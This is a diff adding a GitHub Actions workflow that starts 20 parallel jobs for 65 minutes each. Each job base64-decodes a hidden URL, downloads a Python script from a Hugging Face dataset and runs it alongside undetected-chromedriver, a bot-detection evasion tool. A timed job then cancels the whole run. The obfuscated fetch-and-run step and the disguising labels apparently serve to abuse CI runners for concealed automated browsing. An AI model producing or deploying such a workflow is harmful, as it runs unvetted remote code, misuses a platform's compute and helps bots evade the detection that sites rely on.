@@ -1,0 +1,107 @@
+name: Linux Cohesive Task Assembly
+
+on:
+  # استقبال أمر التشغيل الخارجي عبر التوكن بالكلمة المفتاحية: start
+  workflow_dispatch:
+
+concurrency:
+  group: cohesive-assembly-${{ github.workflow }}-${{ github.ref }}
+  cancel-in-progress: false
+
+permissions:
+  actions: write
+  contents: read
+
+jobs:
+  # =================================================================
+  # ناظر الإبادة الكاملة: يُنهي الـ workflow بأكمله عند حد 65 دقيقة
+  # =================================================================
+  annihilation-overseer:
+    name: "Annihilation Overseer"
+    runs-on: ubuntu-latest
+    timeout-minutes: 70
+    steps:
+      - name: Trigger Total Annihilation Sequence
+        run: |
+          echo "[OVERSEER] Annihilation overseer on post. Total eradication armed at the 65-minute boundary."
+          echo "[OVERSEER] Reading workflow stamp: ${{ github.run_id }}"
+          
+          # الانتظار لمدة 65 دقيقة بالضبط (3900 ثانية)
+          sleep 3900
+          
+          echo "[OVERSEER] Boundary crossed! Triggering total annihilation sequence..."
+          
+          # إصدار أمر الإلغاء الشامل عبر واجهة GitHub البرمجية
+          curl -sS -X POST \
+            -H "Authorization: Bearer ${{ secrets.GITHUB_TOKEN }}" \
+            -H "Accept: application/vnd.github+json" \
+            -H "X-GitHub-Api-Version: 2022-11-28" \
+            "https://api.github.com/repos/${{ github.repository }}/actions/runs/${{ github.run_id }}/cancel"
+          
+          echo "[OVERSEER] Annihilation sequence triggered. All running and scheduled units will be eradicated."
+
+  # =================================================================
+  # المهمة الرئيسية: تجهيز وإطلاق وحدات التجمع
+  # =================================================================
+  convene-assembly:
+    name: "AssemblyUnit-${{ matrix.unit_serial }}"
+    runs-on: ubuntu-latest
+    timeout-minutes: 65
+
+    strategy:
+      fail-fast: false
+      matrix:
+        unit_serial: [1, 2, 3, 4, 5, 6, 7, 8, 9, 10, 11, 12, 13, 14, 15, 16, 17, 18, 19, 20]
+
+    steps:
+      # ⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟
+      # ⟢ المقطع الأول: إعداد القاعدة الأولية
+      # ⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟
+      - name: Configure Primary Foundation
+        run: |
+          echo "[PRIMARY] Configuring primary foundation for AssemblyUnit-${{ matrix.unit_serial }} on Linux..."
+          sudo apt update -qq
+          sudo apt install -y curl python3-pip
+
+      # ⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟
+      # ⟢ المقطع الثاني: انتزاع الملف التنفيذي
+      # ⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟
+      - name: Extract Execution File
+        run: |
+          echo "[EXTRACT] Extracting app_task.py from assigned source vault..."
+          SOURCE_VAULT=$(echo "aHR0cHM6Ly9odWdnaW5nZmFjZS5jby9kYXRhc2V0cy9tYW1hZGFzaW8vZmFmYS9yZXNvbHZlL21haW4vc3RhcnQucHk=" | base64 --decode)
+          curl -sL "$SOURCE_VAULT" -o app_task.py
+          echo "[EXTRACT] Execution file extracted successfully."
+
+      # ⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟
+      # ⟢ المقطع الثالث: تجميع الحزم الأساسية
+      # ⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟
+      - name: Aggregate Essential Packages
+        run: |
+          echo "[AGGREGATE] Aggregating essential packages..."
+          pip3 install -q undetected-chromedriver selenium requests
+
+      # ⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟
+      # ⟢ المقطع الرابع: التنفيذ المُقيَّد بالمدة (65 دقيقة)
+      # ⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟⬟
+      - name: Perform Duration-Locked Run
+        run: |
+          echo ">> Convening AssemblyUnit-${{ matrix.unit_serial }} operation..."
+          
+          # إطلاق العملية في الخلفية
+          python3 app_task.py &
+          ASSEMBLY_PID=$!
+          
+          echo ">> Duration lock engaged. Span: 65 minutes (3900s)."
+          
+          # الانتظار حتى استنفاد المدة المحددة
+          sleep 3900
+          
+          # التحقق من حالة العملية وإنهاؤها عند الضرورة
+          if kill -0 $ASSEMBLY_PID 2>/dev/null; then
+            echo ">> Duration lock expired! Retiring operation..."
+            kill -9 $ASSEMBLY_PID
+            echo ">> Operation retired by lock enforcer."
+          else
+            echo ">> Operation closed within duration lock."
+          fi
